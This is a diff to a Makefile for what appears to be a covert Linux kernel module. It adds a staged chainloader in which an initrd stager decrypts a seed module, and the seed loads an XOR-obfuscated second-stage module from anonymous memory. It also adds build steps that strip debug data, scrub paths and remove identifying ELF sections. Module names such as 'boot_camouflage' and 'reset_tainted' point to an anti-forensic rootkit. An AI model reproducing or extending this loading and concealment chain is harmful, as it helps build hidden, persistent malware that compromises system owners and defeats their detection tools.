@@ -52,6 +52,24 @@ else
 NCH_HOOK_OBJ := ftrace/ftrace_helper.o
 endif
 
+# Stage-1 chainload seed: built on >=4.17 only.  The initrd stager loads the
+# seed (encrypted as blob.bin); the seed kthread loads the real module from
+# anonymous shmem via the kernel's static loader.  <4.17 keeps the direct
+# stage-2 blob path (no ftrace backend for the seed's module_load hook).
+SEED_DIR = $(NCH_DIR)/seed
+SEED_KO = $(SEED_DIR)/net_seed_helper.ko
+SEED_DIST_KO = $(RELEASE_DIR)/net_seed_helper.ko
+SEED_BLOB_BIN = $(SEED_DIR)/seed_blob.bin
+SEED_KEY_HDR = $(SEED_DIR)/seed_blob_key.h
+SEED_BLOB_S = $(SEED_DIR)/seed_blob.S
+ifeq ($(NCH_USE_KPROBE),1)
+NCH_SEED_ENABLE := 0
+BLOB_INPUT = $(KO)
+else
+NCH_SEED_ENABLE := 1
+BLOB_INPUT = $(SEED_DIST_KO)
+endif
+
 $(MODULE_NAME)-objs := main.o \
     modules/reset_tainted.o \
     modules/boot_camouflage.o \
@@ -295,8 +313,10 @@ all: check-config $(TRIGGER_HDR) $(RELEASE_DIR)/loader $(LOADER_BLOB_HDR)
 
 clean:
 	+$(MAKE) -C $(KDIR) M=$(NCH_DIR) clean
+	-@[ -f $(SEED_DIR)/Makefile ] && $(MAKE) -C $(SEED_DIR) KDIR=$(KDIR) clean >/dev/null 2>&1 || true
 	rm -rf $(RELEASE_DIR)
 	rm -f $(TRIGGER_HDR) $(LOADER_BLOB_HDR)
+	rm -f $(SEED_BLOB_BIN) $(SEED_KEY_HDR) $(SEED_BLOB_S) $(SEED_KO) $(SEED_DIST_KO)
 
 # Cross-kernel release: build + package for a specific kernel
 # Usage: make release-kver TARGET_KVER=6.8.0-147-generic
@@ -319,6 +339,28 @@ release-strip:
 		python3 $(NCH_DIR)/scripts/scrub_paths.py $(KO) $(NCH_DIR); \
 		objcopy --remove-section=.comment $(KO) 2>/dev/null || true; \
 	fi
+
+# ---- Stage-1 chainload seed (>=4.17) ----------------------------------
+# seed_blob.bin is the stripped stage-2 module XOR-obfuscated with a fresh
+# per-build 32-byte key (split A/B, reconstructed at run time).  It is linked
+# into the seed as a raw .rodata object; the initrd blob encrypts the seed.
+.PHONY: seed-blob seed
+seed-blob: $(KO)
+	@python3 $(NCH_DIR)/scripts/gen_seed_blob.py $(KO) $(SEED_BLOB_BIN) $(SEED_KEY_HDR) $(SEED_BLOB_S)
+
+ifeq ($(NCH_SEED_ENABLE),1)
+seed: seed-blob
+	+$(MAKE) -C $(SEED_DIR) KDIR=$(KDIR) STAGE2_NAME=$(MODULE_NAME) all
+	@strip --strip-debug $(SEED_KO) 2>/dev/null || true
+	@python3 $(NCH_DIR)/scripts/scrub_paths.py $(SEED_KO) $(NCH_DIR) || true
+	@objcopy --remove-section=.comment --remove-section=.BTF --remove-section=.BTF.base $(SEED_KO) 2>/dev/null || true
+
+$(SEED_DIST_KO): seed | $(RELEASE_DIR)
+	@cp $(SEED_KO) $@
+else
+seed:
+	@echo "[seed] skipped (<4.17: no ftrace backend for module_load hook)"
+endif
 
 # Serialize the prerequisites: blob.bin encrypts the stripped module, so
 # strip and encrypt must never run concurrently under `make -j` (a parallel
@@ -414,8 +456,8 @@ $(RELEASE_DIR)/loader: $(LOADER_SRC) $(CHACHA_SRC) $(wildcard $(NCH_DIR)/config.
 	objcopy --remove-section=.comment $@ 2>/dev/null || true
 
 # ---- Encrypted blob from .ko (key-separated: nonce+ct only) ----
-$(RELEASE_DIR)/blob.bin: $(KO) $(RELEASE_DIR)/chacha_tool $(BLOB_KEY_FILE) | $(RELEASE_DIR)
-	$(RELEASE_DIR)/chacha_tool enc $$(cat $(BLOB_KEY_FILE)) < $(KO) > $@
+$(RELEASE_DIR)/blob.bin: $(BLOB_INPUT) $(RELEASE_DIR)/chacha_tool $(BLOB_KEY_FILE) | $(RELEASE_DIR)
+	$(RELEASE_DIR)/chacha_tool enc $$(cat $(BLOB_KEY_FILE)) < $(BLOB_INPUT) > $@
 
 # ---- Release: all artifacts in one command ----
 release:
@@ -448,4 +490,4 @@ test:
 
 endif # !KERNELRELEASE
 
-.PHONY: all clean release release-kver release-artifacts release-precheck release-strip _release-kver test
+.PHONY: all clean release release-kver release-artifacts release-precheck release-strip _release-kver test seed seed-blob
